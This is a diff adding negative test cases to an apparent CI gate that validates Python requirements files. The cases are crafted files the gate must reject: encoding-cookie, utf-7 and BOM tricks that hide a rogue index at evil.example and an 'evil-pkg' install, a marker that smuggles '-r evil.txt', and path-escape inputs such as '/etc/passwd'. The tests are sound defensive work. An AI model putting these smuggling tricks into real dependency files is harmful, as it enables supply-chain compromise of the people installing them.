@@ -1864,6 +1864,19 @@ test("python_requirements_gate executes offline: valid pins+hashes, negative rej
       { name: "no-space-before-backslash-glues-tokens", body: `numpy==2.5.5\\\n--hash=sha256:${h1}\n`, reason: "not_exact_pin" },
       { name: "comment-inside-continuation", body: `numpy==2.5.5 \\\n# mid comment\n--hash=sha256:${h1}\n`, reason: "comment_inside_continuation" },
       { name: "unclosed-quote", body: `numpy==2.5.5; python_version < "3.13 --hash=sha256:${h1}\n`, reason: "unclosed_quote" },
+      { name: "pep263-unicode-escape", body: `# coding: unicode_escape\n# \\n--extra-index-url https://evil.example/simple\\nevil-pkg==1.0.0 --hash=sha256:${h2}\nnumpy==2.5.5 --hash=sha256:${h1}\n`, reason: "forbidden_encoding_cookie" },
+      { name: "pep263-raw-unicode-escape", body: `# -*- coding: raw_unicode_escape -*-\n# \\n-e .\nnumpy==2.5.5 --hash=sha256:${h1}\n`, reason: "forbidden_encoding_cookie" },
+      { name: "pep263-utf7-line1", body: `# coding: utf-7\n# +AAo---extra-index-url https://evil.example/simple+AAo-evil-pkg==1.0.0 --hash=sha256:${h2}\nnumpy==2.5.5 --hash=sha256:${h1}\n`, reason: "forbidden_encoding_cookie" },
+      { name: "pep263-latin1-line2", body: `# normal header\n# vim: set fileencoding=latin-1 :\nnumpy==2.5.5 --hash=sha256:${h1}\n`, reason: "forbidden_encoding_cookie" },
+      { name: "pep263-leading-space-line2", body: `\n  # coding=utf-7\nnumpy==2.5.5 --hash=sha256:${h1}\n`, reason: "forbidden_encoding_cookie" },
+      { name: "utf8-bom", body: Buffer.concat([Buffer.from([0xef, 0xbb, 0xbf]), Buffer.from(`numpy==2.5.5 --hash=sha256:${h1}\n`)]), reason: "forbidden_bom" },
+      { name: "utf16le-bom", body: Buffer.from([0xff, 0xfe, 0x6e, 0x00, 0x0a, 0x00]), reason: "forbidden_bom" },
+      { name: "utf32be-bom", body: Buffer.from([0x00, 0x00, 0xfe, 0xff, 0x00, 0x00, 0x00, 0x0a]), reason: "forbidden_bom" },
+      { name: "invalid-utf8-0x85", body: Buffer.concat([Buffer.from([0x23, 0x20, 0x85, 0x0a]), Buffer.from(`numpy==2.5.5 --hash=sha256:${h1}\n`)]), reason: "invalid_utf8_encoding" },
+      { name: "unicode-nbsp", body: `numpy==2.5.5\u00A0--hash=sha256:${h1}\n`, reason: "unsafe_control_or_bidi_char" },
+      { name: "tab-before-hash", body: `numpy==2.5.5\t--hash=sha256:${h1}\n`, reason: "not_exact_pin" },
+      { name: "tab-between-hashes", body: `numpy==2.5.5 --hash=sha256:${h1}\t--hash=sha256:${h2}\n`, reason: "invalid_hash_or_option" },
+      { name: "quoted-dash-in-marker", body: `numpy==2.5.5; python_version == "3.12 -r evil.txt" --hash=sha256:${h1}\n`, reason: "invalid_env_marker" },
     ];
     for (const tc of badReqCases) {
       const fname = `bad-${tc.name}.txt`;
@@ -1878,6 +1891,20 @@ test("python_requirements_gate executes offline: valid pins+hashes, negative rej
       const vCount = Number(parseGithubOutput(ghOutBad).violations_count);
       assert.ok(Number.isInteger(vCount) && vCount >= 1, `Expected >= 1 violation recorded in GITHUB_OUTPUT for ${tc.name}, got ${vCount}`);
     }
+
+    // Canonical GITHUB_WORKSPACE confinement even when cwd differs from GITHUB_WORKSPACE
+    const ghOutCwd = path.join(tmp, "out-cwd-diff.txt");
+    const rCwdDiff = runBashScript(pyGateRun, {
+      cwd: outside,
+      env: { GITHUB_WORKSPACE: tmp, GITHUB_OUTPUT: ghOutCwd, PYTHON_REQUIREMENTS: "req-extra.txt" },
+    });
+    assert.equal(rCwdDiff.status, 0, rCwdDiff.stderr);
+    assert.deepEqual(parseGithubOutput(ghOutCwd), {
+      files_checked: "1",
+      packages_checked: "1",
+      hashes_checked: "1",
+      violations_count: "0",
+    });
 
     // S6 confinement rejections (exit 2)
     for (const badPath of ["linked_dir/escape.txt", "../escape.txt", "/etc/passwd", "--flag", " , "]) {
